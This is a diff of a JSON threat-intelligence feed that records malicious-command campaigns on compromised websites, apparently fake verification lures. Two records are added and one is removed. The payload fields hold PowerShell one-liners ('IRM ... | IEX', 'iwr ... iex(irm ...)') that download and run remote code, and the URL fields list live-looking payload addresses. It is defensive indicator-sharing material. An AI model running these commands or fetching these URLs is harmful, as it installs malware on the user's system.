@@ -1,5 +1,53 @@
 [
   {
+    "UrlDomain": "tudiencongnghiep.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "210.2.86.12"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnxpnhw13u50omlundfv0z5",
+    "ScannedAt": "2026-12-14T23:59:33.233000+00:00"
+  },
+  {
+    "UrlDomain": "standardnewsworld.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxnxbl7q13ln0omljctn6mnl",
+    "ScannedAt": "2026-12-14T23:48:37.088000+00:00"
+  },
+  {
     "UrlDomain": "supremecasinoroll.net",
     "DeliveryUrl": [
       "ballardinteractive.com"
@@ -4414,27 +4462,5 @@
     ],
     "ReportId": "cmxgt2fkh00wd0omlel44qw6s",
     "ScannedAt": "2026-12-10T00:15:08.189000+00:00"
-  },
-  {
-    "UrlDomain": "larissapharma.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "210.2.86.93"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxgsbctk00qr0omlyn744j0t",
-    "ScannedAt": "2026-12-09T23:54:04.899000+00:00"
   }
 ]
